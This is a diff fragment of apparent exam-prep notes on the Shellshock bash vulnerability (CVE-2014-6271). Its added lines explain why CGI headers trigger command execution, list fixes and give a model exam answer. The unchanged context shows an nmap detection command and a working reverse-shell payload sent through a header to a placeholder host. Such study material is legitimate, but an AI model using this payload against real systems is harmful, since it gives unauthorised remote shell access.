@@ -15,3 +15,15 @@ nmap -p80 --script http-shellshock --script-args uri=/cgi-bin/status <host>
 ```
 (`echo;` first so the output starts after the header block.) Reverse shell:
 `() { :;}; /bin/bash -i >& /dev/tcp/YOU/443 0>&1`.
+
+## Why it happens
+Old bash (before the 2014 patch) **executes commands written after a function definition** in an
+environment variable when it starts. CGI copies request headers into environment variables
+(`HTTP_USER_AGENT`), so a header like `() { :;}; cmd` runs `cmd` whenever a CGI script starts bash.
+
+## Fix
+- Patch bash (CVE-2014-6271 and follow-ups); remove unused CGI scripts; don't write CGI in shell.
+
+**Explain it (exam)**: "Shellshock (CVE-2014-6271, CWE-78): the CGI script runs under vulnerable bash,
+which executes the command appended to the function definition we placed in the User-Agent header.
+Fix: patch bash, remove shell CGI."
